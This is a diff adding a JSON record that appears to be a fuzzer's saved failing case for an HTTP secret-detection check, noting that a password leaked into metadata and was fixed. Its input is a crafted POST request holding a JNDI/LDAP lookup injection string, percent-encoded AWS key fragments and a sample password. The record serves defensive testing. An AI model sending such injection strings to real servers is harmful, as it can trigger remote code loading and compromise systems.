@@ -1,0 +1,8 @@
+{
+  "target": "http",
+  "kind": "invariant",
+  "message": "payload-injection metadata.sample kept a database-token password; fixed: detection metadata is scrubbed",
+  "seed": 1,
+  "iteration": 394,
+  "input": "POST /upload HTTP/1.1\nHost: example.com\nAutarer hp_FFFFFFFFFFFFFFFFzzzzzzzzzzzzzzzz\n\naws_access_ke%79${jndi:ldap://x}%5f%646%55%5a%5a%46%55%5aZ0001\npassword=Fz9pQ2mW7vX4kL8nR3tY"
+}
